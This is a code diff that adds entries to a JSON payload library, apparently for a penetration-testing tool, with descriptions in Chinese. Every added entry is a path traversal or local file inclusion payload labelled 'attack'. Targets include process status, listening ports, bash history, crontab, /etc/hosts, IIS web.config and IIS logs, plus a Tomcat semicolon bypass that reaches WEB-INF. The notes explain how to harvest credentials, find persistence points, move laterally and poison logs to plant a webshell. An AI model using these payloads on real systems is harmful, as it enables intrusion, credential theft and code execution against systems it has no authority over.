@@ -190,6 +190,130 @@
       "vars": [{ "name": "path", "label": "配置文件路径", "placeholder": "../../../../../../opt/app/config/application-prod.yml", "example": "../../../../../../opt/app/config/application-prod.yml" }],
       "risk": "attack",
       "source": "通用渗透测试经验"
+    },
+    {
+      "id": "lfi-proc-status",
+      "title": "读取进程状态与权限",
+      "category": "Linux 系统",
+      "code": "../../../../../../proc/self/status",
+      "desc": "查看当前进程 UID、CapEff、Seccomp 与命名空间，判断是否在容器内以及可用提权面。",
+      "tags": [
+        "lfi",
+        "linux",
+        "proc"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "lfi-proc-net-tcp",
+      "title": "读取本机监听端口",
+      "category": "Linux 系统",
+      "code": "../../../../../../proc/net/tcp",
+      "desc": "端口以十六进制显示，缺少 ss/netstat 时可据此还原监听服务；tcp6 可看 IPv6。",
+      "tags": [
+        "lfi",
+        "linux",
+        "proc"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "lfi-bash-history",
+      "title": "读取命令历史",
+      "category": "Linux 系统",
+      "code": "../../../../../../home/{{user}}/.bash_history",
+      "desc": "运维历史常包含数据库连接、部署路径与临时口令；root 用户对应 /root/.bash_history。",
+      "tags": [
+        "lfi",
+        "linux",
+        "history"
+      ],
+      "vars": [
+        "user"
+      ],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "lfi-crontab",
+      "title": "读取定时任务",
+      "category": "Linux 系统",
+      "code": "../../../../../../etc/crontab",
+      "desc": "定位周期性执行的脚本与运行用户，寻找应用可写的计划任务实现持久化。",
+      "tags": [
+        "lfi",
+        "linux",
+        "cron"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "lfi-etc-hosts",
+      "title": "读取内网主机映射",
+      "category": "Linux 系统",
+      "code": "../../../../../../etc/hosts",
+      "desc": "获取内网主机名与 IP 映射，为横向移动和虚拟主机枚举提供线索。",
+      "tags": [
+        "lfi",
+        "linux",
+        "network"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "lfi-tomcat-semicolon",
+      "title": "Tomcat 路径参数绕过",
+      "category": "编码绕过",
+      "code": "..;/..;/..;/WEB-INF/web.xml",
+      "desc": "利用 Tomcat 对分号路径参数的处理绕过 ../ 规范化，读取 WEB-INF 下受保护文件。",
+      "tags": [
+        "lfi",
+        "tomcat",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "HackTricks"
+    },
+    {
+      "id": "lfi-win-webconfig",
+      "title": "读取 IIS web.config",
+      "category": "Windows 系统",
+      "code": "..\\..\\..\\inetpub\\wwwroot\\web.config",
+      "desc": "IIS 站点配置常包含数据库连接串、机器密钥与自定义处理器配置。",
+      "tags": [
+        "lfi",
+        "windows",
+        "iis"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "lfi-win-iis-log",
+      "title": "读取 IIS 访问日志",
+      "category": "Windows 系统",
+      "code": "..\\..\\..\\inetpub\\logs\\LogFiles\\W3SVC1\\{{logfile}}",
+      "desc": "定位日志文件后可配合 UA 投毒写马；文件名按日期变化，需先读目录或猜测。",
+      "tags": [
+        "lfi",
+        "windows",
+        "iis"
+      ],
+      "vars": [
+        "logfile"
+      ],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
     }
   ]
 }
